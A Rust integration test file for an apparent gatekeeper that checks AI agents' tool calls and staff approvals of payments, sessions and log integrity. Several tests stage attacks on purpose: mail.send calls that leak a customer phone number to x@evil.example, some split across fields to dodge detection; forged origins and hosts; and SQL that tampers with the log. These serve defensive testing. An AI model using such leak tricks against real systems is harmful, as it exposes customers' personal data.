@@ -1,0 +1,581 @@
+//! The two doors, tested the way agents and browsers use them: over real connections.
+#![allow(clippy::unwrap_used, clippy::panic)]
+
+use keptgate::agents;
+use keptgate::company::{self, Company, MovableClock};
+use keptgate::config::Config;
+use keptgate::console::{Console, Live, hash_password};
+use keptgate::engine::{ApprovedTool, ApprovedTools, Engine};
+use keptgate::store::Store;
+use reqwest::{Client, Response, StatusCode};
+use serde_json::{Value, json};
+use std::collections::HashMap;
+use std::path::PathBuf;
+use std::sync::Arc;
+use std::time::Duration;
+
+const PHONE: &str = "+91 98200 11234";
+
+struct Gate {
+    engine: Arc<Engine>,
+    company: Arc<Company>,
+    agents: String,
+    staff: String,
+    keys: HashMap<String, String>,
+    http: Client,
+}
+
+async fn doors(engine: &Arc<Engine>) -> (String, String) {
+    let live = Live::new(engine.clone());
+    let (a, s) = (tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap(), tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap());
+    let (agents, staff) = (a.local_addr().unwrap().to_string(), s.local_addr().unwrap().to_string());
+    tokio::spawn(axum::serve(a, agents::router(live.clone())).into_future());
+    tokio::spawn(axum::serve(s, Console::new(live, vec![staff.clone()], false, None).router()).into_future());
+    (agents, staff)
+}
+
+impl Gate {
+    async fn open() -> Self {
+        Self::with(&company::SETTINGS.replace("hold_seconds = 0", "hold_seconds = 20")).await
+    }
+
+    async fn with(settings: &str) -> Self {
+        let company = Arc::new(Company::default());
+        let engine = Arc::new(company::open(&company, settings, &MovableClock::default(), None).unwrap());
+        let (agents, staff) = doors(&engine).await;
+        let mut keys = HashMap::new();
+        for agent in engine.config.agents.keys().map(String::as_str).chain([agents::ORCHESTRATOR]) {
+            keys.insert(agent.to_owned(), engine.store().new_agent_key(agent, 0).unwrap());
+        }
+        let hash = hash_password("right").unwrap();
+        engine.store().work(|w| w.set_staff("Asha Rao", Some(&hash), 0)).unwrap();
+        Gate { engine, company, agents, staff, keys, http: Client::new() }
+    }
+
+    async fn post(&self, agent: &str, path: &str, headers: &[(&str, &str)], body: &Value) -> Response {
+        let mut request = self.http.post(format!("http://{}{path}", self.agents)).bearer_auth(&self.keys[agent]).json(body);
+        for (name, value) in headers {
+            request = request.header(*name, *value);
+        }
+        request.send().await.unwrap()
+    }
+
+    /// A request in the 2026 protocol, with its matching headers.
+    async fn modern(&self, agent: &str, method: &str, mut params: Value) -> Response {
+        params["_meta"] = json!({ "io.modelcontextprotocol/protocolVersion": "2026-07-28", "io.modelcontextprotocol/clientCapabilities": {} });
+        let name = params["name"].as_str().unwrap_or_default().to_owned();
+        let headers = [("mcp-protocol-version", "2026-07-28"), ("mcp-method", method), ("mcp-name", name.as_str())];
+        self.post(agent, "/mcp", &headers, &json!({ "jsonrpc": "2.0", "id": 7, "method": method, "params": params })).await
+    }
+
+    async fn call(&self, agent: &str, tool: &str, args: Value) -> (bool, String) {
+        let reply: Value = self.modern(agent, "tools/call", json!({ "name": tool, "arguments": args })).await.json().await.unwrap();
+        let result = &reply["result"];
+        (result["isError"] == json!(true), result["content"][0]["text"].as_str().unwrap_or_default().to_owned())
+    }
+
+    fn payments(&self) -> usize {
+        self.company.journal().iter().filter(|d| d.tool == "bank.pay").count()
+    }
+
+    async fn staff(&self, path: &str, cookie: &str, body: Option<Value>) -> Response {
+        let url = format!("http://{}{path}", self.staff);
+        let request = match body {
+            Some(body) => self.http.post(url).json(&body),
+            None => self.http.get(url),
+        };
+        request.header("cookie", cookie).send().await.unwrap()
+    }
+
+    async fn sign_in(&self) -> String {
+        let reply = self.staff("/api/login", "", Some(json!({ "name": "Asha Rao", "password": "right" }))).await;
+        assert_eq!(reply.status(), StatusCode::OK);
+        let cookie = reply.headers()["set-cookie"].to_str().unwrap().to_owned();
+        assert!(cookie.contains("HttpOnly") && cookie.contains("SameSite=Strict"), "{cookie}");
+        cookie.split(';').next().unwrap().to_owned()
+    }
+}
+
+// ---------- The door for agents ----------
+
+#[tokio::test(flavor = "multi_thread")]
+async fn only_an_agent_with_its_own_key_gets_in() {
+    let gate = Gate::open().await;
+    let list = json!({ "jsonrpc": "2.0", "id": 1, "method": "tools/list" });
+    let url = format!("http://{}/mcp", gate.agents);
+    assert_eq!(gate.http.post(&url).json(&list).send().await.unwrap().status(), 401);
+    for wrong in ["", "right", "kept_", &gate.keys["bank_agent".replace("bank", "inbox").as_str()][..20]] {
+        assert_eq!(gate.http.post(&url).bearer_auth(wrong).json(&list).send().await.unwrap().status(), 401, "{wrong}");
+    }
+    assert_eq!(gate.post("inbox_agent", "/mcp", &[("origin", "https://evil.example")], &list).await.status(), 403);
+    assert_eq!(gate.http.get(&url).bearer_auth(&gate.keys["inbox_agent"]).send().await.unwrap().status(), 405);
+    // A new key ends the old one.
+    gate.engine.store().new_agent_key("inbox_agent", 0).unwrap();
+    assert_eq!(gate.post("inbox_agent", "/mcp", &[], &list).await.status(), 401);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn the_2026_protocol_works_and_its_headers_must_match() {
+    let gate = Gate::open().await;
+    let found: Value = gate.modern("inbox_agent", "server/discover", json!({})).await.json().await.unwrap();
+    assert_eq!(found["result"]["resultType"], "complete");
+    assert!(found["result"]["supportedVersions"].as_array().unwrap().contains(&json!("2026-07-28")));
+
+    let list: Value = gate.modern("payments_agent", "tools/list", json!({})).await.json().await.unwrap();
+    let names: Vec<_> = list["result"]["tools"].as_array().unwrap().iter().map(|t| t["name"].as_str().unwrap().to_owned()).collect();
+    assert_eq!(names, ["bank_pay", "kept_inbox", "kept_recall"], "an agent sees its own tools and no others");
+
+    let (failed, text) = gate.call("payments_agent", "bank_pay", json!({ "account": "50100311742071", "amount": 500 })).await;
+    assert!(!failed && text.starts_with("Paid"), "{text}");
+    let (failed, text) = gate.call("payments_agent", "bank_pay", json!({ "account": "91820044508823", "amount": 500 })).await;
+    assert!(failed && text.starts_with("Blocked by Kept. Our staff never added this account."), "{text}");
+
+    let meta = json!({ "io.modelcontextprotocol/protocolVersion": "2026-07-28", "io.modelcontextprotocol/clientCapabilities": {} });
+    let pay = json!({ "jsonrpc": "2.0", "id": 1, "method": "tools/call", "params": { "name": "bank_pay", "arguments": {}, "_meta": meta } });
+    for headers in [
+        vec![],
+        vec![("mcp-protocol-version", "2025-11-25"), ("mcp-method", "tools/call"), ("mcp-name", "bank_pay")],
+        vec![("mcp-protocol-version", "2026-07-28"), ("mcp-method", "tools/list"), ("mcp-name", "bank_pay")],
+        vec![("mcp-protocol-version", "2026-07-28"), ("mcp-method", "tools/call"), ("mcp-name", "kept_inbox")],
+    ] {
+        let reply = gate.post("payments_agent", "/mcp", &headers, &pay).await;
+        assert_eq!(reply.status(), 400);
+        assert_eq!(reply.json::<Value>().await.unwrap()["error"]["code"], -32020);
+    }
+    let mut future = pay.clone();
+    future["params"]["_meta"]["io.modelcontextprotocol/protocolVersion"] = json!("2031-01-01");
+    let reply = gate.post("payments_agent", "/mcp", &[], &future).await;
+    assert_eq!(reply.status(), 400);
+    let error = reply.json::<Value>().await.unwrap()["error"].clone();
+    assert_eq!((error["code"].clone(), error["data"]["requested"].clone()), (json!(-32022), json!("2031-01-01")));
+    assert_eq!(gate.modern("inbox_agent", "resources/list", json!({})).await.status(), 404);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn the_older_protocol_works() {
+    let gate = Gate::open().await;
+    for (asked, given) in [("2025-06-18", "2025-06-18"), ("2025-11-25", "2025-11-25"), ("1999-01-01", "2025-11-25")] {
+        let hello = json!({ "jsonrpc": "2.0", "id": 1, "method": "initialize", "params": { "protocolVersion": asked, "capabilities": {}, "clientInfo": {} } });
+        let reply: Value = gate.post("payments_agent", "/mcp", &[], &hello).await.json().await.unwrap();
+        assert_eq!(reply["result"]["protocolVersion"], given);
+    }
+    let ready = json!({ "jsonrpc": "2.0", "method": "notifications/initialized" });
+    assert_eq!(gate.post("payments_agent", "/mcp", &[], &ready).await.status(), 202);
+    let pay = json!({ "jsonrpc": "2.0", "id": "x", "method": "tools/call", "params": { "name": "bank_pay", "arguments": { "account": "50100311742071", "amount": 500 } } });
+    let reply: Value = gate.post("payments_agent", "/mcp", &[("mcp-protocol-version", "2025-06-18")], &pay).await.json().await.unwrap();
+    assert_eq!((reply["id"].clone(), reply["result"]["isError"].clone()), (json!("x"), json!(false)));
+    assert!(reply["result"].get("resultType").is_none(), "older agents do not know this field");
+
+    assert_eq!(gate.post("payments_agent", "/mcp", &[("mcp-protocol-version", "1999-01-01")], &pay).await.status(), 400);
+    assert_eq!(gate.post("payments_agent", "/mcp", &[], &json!([pay, pay])).await.status(), 400, "many requests in one are refused");
+    assert_eq!(gate.payments(), 1);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn an_agent_cannot_shake_off_what_it_has_read() {
+    let gate = Gate::open().await;
+    gate.call("support_agent", "orders_find", json!({ "search": "ORD-7781" })).await;
+    let hello = json!({ "to": ["x@newspaper.example"], "body": "Hello" });
+    let check = |body: Value| json!({ "tool": "mail.send", "args": body });
+    assert_eq!(gate.post("support_agent", "/v1/new-task", &[], &json!({ "agents": ["support_agent"] })).await.status(), 403);
+    let engine = gate.engine.clone();
+    let ask = engine.call("support_agent", "mail.send", hello.clone(), Duration::ZERO).await;
+    assert!(ask.waiting.is_some());
+    for wrong in [json!({}), json!({ "agents": [] }), json!({ "agents": ["nobody"] })] {
+        assert_eq!(gate.post(agents::ORCHESTRATOR, "/v1/new-task", &[], &wrong).await.status(), 400);
+    }
+    assert_eq!(gate.post(agents::ORCHESTRATOR, "/v1/new-task", &[], &json!({ "agents": ["inbox_agent"] })).await.status(), 200);
+    assert!(
+        engine.call("support_agent", "mail.send", hello.clone(), Duration::ZERO).await.waiting.is_some(),
+        "another agent's new task changes nothing"
+    );
+    assert_eq!(gate.post(agents::ORCHESTRATOR, "/v1/new-task", &[], &json!({ "agents": ["support_agent"] })).await.status(), 200);
+    assert!(engine.call("support_agent", "mail.send", hello.clone(), Duration::ZERO).await.waiting.is_none());
+    // A tool on a server never runs through the SDK's door as if the agent had it.
+    let before = gate.company.journal().len();
+    let reply: Value = gate.post("support_agent", "/v1/check", &[], &check(hello)).await.json().await.unwrap();
+    assert_eq!((reply["verdict"].clone(), gate.company.journal().len()), (json!("block"), before));
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_tool_inside_the_agents_program_goes_through_the_same_rules() {
+    let settings = company::SETTINGS.replace("bank.command = \"demo\"", "bank.sdk = true");
+    let gate = Gate::with(&settings).await;
+    let check = |account: &str| json!({ "tool": "bank.pay", "args": { "account": account, "amount": 500 } });
+    let reply: Value = gate.post("payments_agent", "/v1/check", &[], &check("5010 0311 7420 71")).await.json().await.unwrap();
+    assert_eq!(
+        (reply["verdict"].clone(), reply["args"]["account"].clone()),
+        (json!("allow"), json!("50100311742071")),
+        "the file's own spelling is used"
+    );
+    let report = json!({ "action": reply["action"], "result": { "done": true } });
+    assert_eq!(gate.post("inbox_agent", "/v1/report", &[], &report).await.status(), 400, "another agent cannot report it");
+    assert_eq!(gate.post("payments_agent", "/v1/report", &[], &report).await.status(), 200);
+    let reply: Value = gate.post("payments_agent", "/v1/check", &[], &check("91820044508823")).await.json().await.unwrap();
+    assert_eq!(reply["verdict"], "block");
+    assert!(reply.get("args").is_none());
+    let (failed, _) = gate.call("payments_agent", "bank_pay", json!({ "account": "50100311742071", "amount": 500 })).await;
+    assert!(failed, "the gate cannot run a tool that is in the agent's program");
+}
+
+// ---------- The door for staff ----------
+
+#[tokio::test(flavor = "multi_thread")]
+async fn only_signed_in_staff_see_the_screens() {
+    let gate = Gate::open().await;
+    for path in ["/api/promises", "/api/waiting", "/api/activity", "/api/activity/1", "/api/demo"] {
+        assert_eq!(gate.staff(path, "", None).await.status(), 401, "{path}");
+        assert_eq!(gate.staff(path, &format!("kept={}", gate.keys["inbox_agent"]), None).await.status(), 401, "{path}");
+    }
+    let cookie = gate.sign_in().await;
+    assert_eq!(gate.staff("/api/promises", &cookie, None).await.status(), 200);
+    assert_eq!(gate.staff("/api/demo", &cookie, None).await.status(), 404);
+
+    let url = format!("http://{}/api/waiting", gate.staff);
+    let elsewhere = gate.http.get(&url).header("cookie", &cookie).header("host", "evil.example").send().await.unwrap();
+    assert_eq!(elsewhere.status(), 421, "another name for this computer");
+    let other_page = gate.http.get(&url).header("cookie", &cookie).header("origin", "http://evil.example").send().await.unwrap();
+    assert_eq!(other_page.status(), 403);
+    let form = gate.http.post(format!("{url}/x")).header("cookie", &cookie).body("yes=true").send().await.unwrap();
+    assert_eq!(form.status(), 403, "a form on another page cannot say yes");
+    let page = gate.http.get(format!("http://{}/", gate.staff)).send().await.unwrap();
+    assert!(page.headers()["content-security-policy"].to_str().unwrap().contains("default-src 'none'"));
+
+    // Someone who no longer works here is out at once.
+    gate.engine.store().work(|w| w.set_staff("Asha Rao", None, 0)).unwrap();
+    assert_eq!(gate.staff("/api/promises", &cookie, None).await.status(), 401);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn guessing_passwords_is_slowed_down() {
+    let gate = Gate::open().await;
+    let attempt =
+        async |name: &str, password: &str| gate.staff("/api/login", "", Some(json!({ "name": name, "password": password }))).await.status().as_u16();
+    for _ in 0..5 {
+        assert_eq!(attempt("Asha Rao", "wrong").await, 401);
+    }
+    assert_eq!(attempt("asha rao ", "right").await, 429);
+    assert_eq!(attempt("Nobody", "right").await, 401);
+
+    // Many guesses at the same moment are no more than five.
+    let mut all = tokio::task::JoinSet::new();
+    for i in 0..12 {
+        let request = gate.http.post(format!("http://{}/api/login", gate.staff)).json(&json!({ "name": "Somebody", "password": i.to_string() }));
+        all.spawn(async move { request.send().await.unwrap().status().as_u16() });
+    }
+    let answers = all.join_all().await;
+    assert_eq!(answers.iter().filter(|s| **s == 401).count(), 5, "{answers:?}");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_new_password_ends_every_session() {
+    let gate = Gate::open().await;
+    let cookie = gate.sign_in().await;
+    assert_eq!(gate.staff("/api/waiting", &cookie, None).await.status(), 200);
+    let hash = hash_password("newer").unwrap();
+    gate.engine.store().work(|w| w.set_staff("Asha Rao", Some(&hash), 0)).unwrap();
+    assert_eq!(gate.staff("/api/waiting", &cookie, None).await.status(), 401);
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_waiting_payment_runs_once_a_person_says_yes() {
+    let gate = Arc::new(Gate::open().await);
+    let paying = {
+        let gate = gate.clone();
+        tokio::spawn(async move { gate.call("payments_agent", "bank_pay", json!({ "account": "50100311742071", "amount": 300000 })).await })
+    };
+    let cookie = gate.sign_in().await;
+    let request = loop {
+        let list: Value = gate.staff("/api/waiting", &cookie, None).await.json().await.unwrap();
+        if let Some(request) = list["waiting"].get(0) {
+            break request.clone();
+        }
+        tokio::time::sleep(Duration::from_millis(20)).await;
+    };
+    assert_eq!(gate.payments(), 0);
+    assert_eq!(request["request"]["args"]["amount"], "300000", "numbers are sent as text, because browsers round large ones");
+    let path = format!("/api/waiting/{}", request["id"].as_str().unwrap());
+    let wrong = gate.staff(&path, &cookie, Some(json!({ "yes": true, "print": "something else" }))).await;
+    assert_eq!(wrong.status(), 400, "a yes must be for what the person saw");
+    let yes = json!({ "yes": true, "print": request["print"] });
+    assert_eq!(gate.staff(&path, "", Some(yes.clone())).await.status(), 401);
+    assert_eq!(gate.staff(&path, &cookie, Some(yes.clone())).await.status(), 200);
+    assert_eq!(gate.staff(&path, &cookie, Some(yes)).await.status(), 400, "one answer is enough");
+    let (failed, text) = paying.await.unwrap();
+    assert!(!failed && text.starts_with("Paid"), "{text}");
+    assert_eq!(gate.payments(), 1);
+    let activity: Value = gate.staff("/api/activity", &cookie, None).await.json().await.unwrap();
+    assert_eq!(activity["lines"][0]["approved_by"], "Asha Rao");
+}
+
+// ---------- When things go wrong ----------
+
+#[tokio::test(flavor = "multi_thread")]
+async fn payments_at_the_same_moment_share_one_limit() {
+    let gate = Arc::new(Gate::with(company::SETTINGS).await);
+    let mut all = tokio::task::JoinSet::new();
+    for i in 0..20 {
+        let gate = gate.clone();
+        all.spawn(async move {
+            gate.call("payments_agent", "bank_pay", json!({ "account": "50100311742071", "amount": 50000, "reference": i.to_string() })).await
+        });
+    }
+    while all.join_next().await.is_some() {}
+    assert_eq!(gate.payments(), 4, "₹2,00,000 is four times ₹50,000");
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn customer_data_and_card_numbers_never_reach_the_data_file() {
+    let dir = Folder::new();
+    let file = dir.0.join("kept.db");
+    let company = Arc::new(Company::default());
+    let engine = Arc::new(company::open(&company, company::SETTINGS, &MovableClock::default(), Some(&file)).unwrap());
+    let call = async |agent, tool, args| engine.call(agent, tool, args, Duration::ZERO).await;
+    assert!(call("support_agent", "orders.find", json!({ "search": "ORD-7781" })).await.result.to_string().contains(PHONE));
+    call("support_agent", "orders.find", json!({ "search": PHONE })).await;
+    call("support_agent", "mail.send", json!({ "to": ["warehouse@meridian-stores.example"], "body": format!("Call {PHONE}") })).await;
+    call("support_agent", "mail.send", json!({ "to": ["x@evil.example"], "body": format!("Call {PHONE}") })).await;
+    call("support_agent", "payments.refund", json!({ "order": "ORD-7781", "card": "4111-1111-1111-1842", "amount": 10 })).await;
+    call("support_agent", "payments.refund", json!({ "order": "ORD-7781", "card": "4999-0000-0000-0001", "amount": 10 })).await;
+    call("support_agent", "payments.refund", json!({ "order": "ORD-7781", "card": ["4999-0000-0000-0001"], "amount": 10 })).await;
+    // A search holds data before the gate has seen it, and a value can be split or be the name of another.
+    call("support_agent", "orders.find", json!({ "search": "zoya@homemail.example" })).await;
+    call("support_agent", "mail.send", json!({ "to": ["x@evil.example"], "subject": "+91 98200", "body": "11234" })).await;
+    call("support_agent", "mail.send", json!({ "to": ["x@evil.example"], "body": { PHONE: "x" } })).await;
+    call("support_agent", "mail.send", json!({ "to": ["warehouse@meridian-stores.example"], "body": "Card 4111 1111 1111 1111" })).await;
+    drop(engine);
+    let mut bytes = std::fs::read(&file).unwrap();
+    bytes.extend(std::fs::read(dir.0.join("kept.db-wal")).unwrap_or_default());
+    let holds = |text: &str| bytes.windows(text.len()).any(|w| w == text.as_bytes());
+    assert!(holds("orders.find"), "the search itself works");
+    for secret in [
+        PHONE,
+        "919820011234",
+        "Meera",
+        "meera.pillai@homemail.example",
+        "Lake View",
+        "4111-1111-1111-1842",
+        "4111111111111842",
+        "4999-0000-0000-0001",
+        "4999000000000001",
+        "zoya",
+        "98200",
+        "4111 1111",
+    ] {
+        assert!(!holds(secret), "{secret} is in the data file");
+    }
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_changed_log_is_noticed() {
+    let dir = Folder::new();
+    let file = dir.0.join("kept.db");
+    let company = Arc::new(Company::default());
+    let open = || Arc::new(company::open(&company, company::SETTINGS, &MovableClock::default(), Some(&file)).unwrap());
+    let engine = open();
+    engine.call("payments_agent", "bank.pay", json!({ "account": "91820044508823", "amount": 5 }), Duration::ZERO).await;
+    engine.call("payments_agent", "bank.pay", json!({ "account": "50100311742071", "amount": 5 }), Duration::ZERO).await;
+    assert_eq!(engine.store().verify_log().unwrap().0, 4);
+    assert!(engine.trouble().is_none());
+    drop(engine);
+    let changes = [
+        "UPDATE log SET verdict = 'allow' WHERE id = 2",
+        "UPDATE log SET at = at + 1 WHERE id = 1",
+        "DELETE FROM log WHERE id = 3",
+        "DELETE FROM log WHERE id = 1",
+    ];
+    for change in changes {
+        let copy = dir.0.join("copy.db");
+        std::fs::copy(&file, &copy).unwrap();
+        rusqlite::Connection::open(&copy).unwrap().execute(change, []).unwrap();
+        assert!(Store::open(Some(&copy)).unwrap().verify_log().is_err(), "{change}");
+        std::fs::remove_file(&copy).unwrap();
+    }
+    assert!(open().trouble().is_none());
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn nothing_runs_when_the_log_cannot_be_written() {
+    let dir = Folder::new();
+    let file = dir.0.join("kept.db");
+    let company = Arc::new(Company::default());
+    let engine = Arc::new(company::open(&company, company::SETTINGS, &MovableClock::default(), Some(&file)).unwrap());
+    let other = rusqlite::Connection::open(&file).unwrap();
+    other.execute_batch("BEGIN IMMEDIATE").unwrap();
+    let pay = json!({ "account": "50100311742071", "amount": 5 });
+    let outcome = engine.call("payments_agent", "bank.pay", pay.clone(), Duration::ZERO).await;
+    assert_eq!(outcome.decision.verdict, keptgate_core::Verdict::Block);
+    assert!(company.journal().is_empty());
+    other.execute_batch("ROLLBACK").unwrap();
+    assert_eq!(engine.call("payments_agent", "bank.pay", pay, Duration::ZERO).await.decision.verdict, keptgate_core::Verdict::Allow);
+}
+
+// ---------- Real tool servers ----------
+
+/// A new, empty folder that is removed afterwards.
+struct Folder(PathBuf);
+
+impl Folder {
+    fn new() -> Self {
+        let path = std::env::temp_dir().join(format!("keptgate-test-{}", keptgate::store::random_name(9).unwrap()));
+        std::fs::create_dir(&path).unwrap();
+        Folder(path)
+    }
+}
+
+impl Drop for Folder {
+    fn drop(&mut self) {
+        let _ = std::fs::remove_dir_all(&self.0);
+    }
+}
+
+fn example_server() -> PathBuf {
+    // Cargo builds the examples next to the tests.
+    let mut dir = std::env::current_exe().unwrap();
+    let name = format!("tools{}", std::env::consts::EXE_SUFFIX);
+    while dir.pop() {
+        let file = dir.join("examples").join(&name);
+        if file.is_file() {
+            return file;
+        }
+    }
+    panic!("the example server was not built");
+}
+
+const SMALL: &str = r#"
+[company]
+name = "Small"
+currency = "INR"
+payment_limit = 1000
+[gate]
+tool_timeout_seconds = 2
+[suppliers]
+from = { file = "suppliers.csv" }
+account = "account"
+added_by = "added_by"
+[servers]
+bank = SERVER
+[tools."bank.pay"]
+type = "pay"
+label = "system"
+account = "account"
+amount = "amount"
+[tools."bank.slow"]
+type = "read"
+label = "system"
+[tools."bank.env"]
+type = "read"
+label = "system"
+[tools."bank.process"]
+type = "read"
+label = "system"
+[agents]
+payer = ["bank.pay", "bank.slow", "bank.env", "bank.process"]
+"#;
+
+/// A gate in front of a real server, with everything approved that the server offers at the start.
+async fn small(dir: &Folder, server: &str) -> Arc<Engine> {
+    std::fs::write(dir.0.join("suppliers.csv"), "name,account,added_by\nNorthlane,501 003,Asha\n").unwrap();
+    let config = || Config::parse(&SMALL.replace("SERVER", server), &dir.0).unwrap();
+    let open = |approved| Engine::new(config(), approved, Store::open(None).unwrap(), HashMap::new(), Box::new(company::real_time)).unwrap();
+    let live = open(ApprovedTools::new()).describe_servers().await.unwrap();
+    let approve = |definition| ApprovedTool { definition, approved_by: "Asha".into(), approved_at: 0 };
+    Arc::new(open(live.into_iter().map(|(name, d)| (name, approve(d))).collect()))
+}
+
+async fn say(engine: &Arc<Engine>, tool: &str, args: Value) -> String {
+    engine.call("payer", tool, args, Duration::ZERO).await.result["content"][0]["text"].as_str().unwrap().to_owned()
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_program_of_either_generation_works_and_sees_no_secrets() {
+    for generation in ["old", "new"] {
+        let dir = Folder::new();
+        let server = format!("{{ command = {:?}, args = [{generation:?}], env = {{ KEPT_TEST_OWN = \"1\" }} }}", example_server().to_string_lossy());
+        let engine = small(&dir, &server).await;
+        // CARGO_PKG_NAME is set for the tests, so the gate has it, but the program must not get it.
+        assert_eq!(say(&engine, "bank.env", json!({})).await, "KEPT_TEST_OWN", "{generation}");
+        assert_eq!(say(&engine, "bank.pay", json!({ "account": "501-003", "amount": 5 })).await, "Paid 5 to \"501 003\"", "{generation}");
+        assert!(say(&engine, "bank.pay", json!({ "account": "501004", "amount": 5 })).await.starts_with("Blocked"));
+
+        let text = say(&engine, "bank.slow", json!({})).await;
+        assert!(text.starts_with("Nobody knows whether this was carried out") && text.contains("Do not try again"), "{text}");
+
+        // After three late answers in a row the program is started again.
+        let first = say(&engine, "bank.process", json!({})).await;
+        assert_eq!(say(&engine, "bank.process", json!({})).await, first);
+        let mut slow = tokio::task::JoinSet::new();
+        for _ in 0..3 {
+            let engine = engine.clone();
+            slow.spawn(async move { say(&engine, "bank.slow", json!({})).await });
+        }
+        while slow.join_next().await.is_some() {}
+        assert_ne!(say(&engine, "bank.process", json!({})).await, first, "{generation}");
+
+        std::fs::remove_file(dir.0.join("suppliers.csv")).unwrap();
+        let text = say(&engine, "bank.pay", json!({ "account": "501003", "amount": 5 })).await;
+        assert!(text.contains("The supplier file could not be read"), "{text}");
+    }
+}
+
+/// An older web server that uses sessions and answers in a stream. It forgets the first session.
+async fn older_web_server() -> String {
+    use axum::http::HeaderMap;
+    use std::sync::atomic::{AtomicU32, Ordering};
+    let sessions = Arc::new(AtomicU32::new(0));
+    let answer = move |headers: HeaderMap, axum::Json(message): axum::Json<Value>| {
+        let sessions = sessions.clone();
+        async move {
+            let header = |name: &str| headers.get(name).and_then(|v| v.to_str().ok()).unwrap_or_default().to_owned();
+            let refuse = |status: u16| axum::http::Response::builder().status(status).body(String::new()).unwrap();
+            if header("x-key") != "KEY" {
+                return refuse(401);
+            }
+            let method = message["method"].as_str().unwrap_or_default().to_owned();
+            let result = match method.as_str() {
+                "initialize" => json!({ "protocolVersion": "2025-06-18", "capabilities": {}, "serverInfo": {} }),
+                "server/discover" => return refuse(400),
+                "notifications/initialized" => return refuse(202),
+                _ if header("mcp-protocol-version") != "2025-06-18" => return refuse(400),
+                _ if header("mcp-session-id") != sessions.load(Ordering::SeqCst).to_string() => return refuse(404),
+                "tools/list" => json!({ "tools": (["pay", "slow", "env"].map(|name| json!({ "name": name, "inputSchema": { "type": "object" } }))) }),
+                _ => {
+                    if sessions.load(Ordering::SeqCst) == 1 {
+                        sessions.store(2, Ordering::SeqCst); // forget the session once
+                        return refuse(404);
+                    }
+                    json!({ "content": [{ "type": "text", "text": "Paid over a stream" }] })
+                }
+            };
+            let mut reply = axum::http::Response::builder().header("content-type", "text/event-stream");
+            if method == "initialize" {
+                let id = sessions.fetch_max(1, Ordering::SeqCst).max(1);
+                reply = reply.header("mcp-session-id", id.to_string());
+            }
+            let note = json!({ "jsonrpc": "2.0", "method": "notifications/progress", "params": {} });
+            let message = json!({ "jsonrpc": "2.0", "id": message["id"], "result": result });
+            reply.body(format!(": hello\r\n\r\ndata: {note}\r\n\r\nevent: message\r\ndata: {message}\r\n\r\n")).unwrap()
+        }
+    };
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let address = listener.local_addr().unwrap();
+    tokio::spawn(axum::serve(listener, axum::Router::new().route("/mcp", axum::routing::post(answer))).into_future());
+    format!("http://{address}/mcp")
+}
+
+#[tokio::test(flavor = "multi_thread")]
+async fn a_web_server_of_either_generation_works() {
+    // The key comes from the environment. Cargo sets this variable for every test.
+    let old = older_web_server().await.replace("http://", "");
+    let dir = Folder::new();
+    std::fs::write(dir.0.join("x"), "").unwrap();
+    let engine = small(&dir, &format!("{{ url = \"http://{old}\", headers_from = {{ x-key = \"KEPT_TEST_KEY\" }} }}")).await;
+    assert_eq!(say(&engine, "bank.pay", json!({ "account": "501003", "amount": 5 })).await, "Paid over a stream");
+
+    // The gate itself is a server of the new generation, so one gate can stand behind another.
+    let inner = Gate::with(company::SETTINGS).await;
+    let settings = SMALL.replace("SERVER", &format!("{{ url = \"http://{}/mcp\" }}", inner.agents));
+    let config = Config::parse(&settings, &dir.0).unwrap();
+    let refused = Engine::new(config, ApprovedTools::new(), Store::open(None).unwrap(), HashMap::new(), Box::new(company::real_time)).unwrap();
+    assert!(refused.describe_servers().await.is_err(), "without a key the inner gate says no");
+}
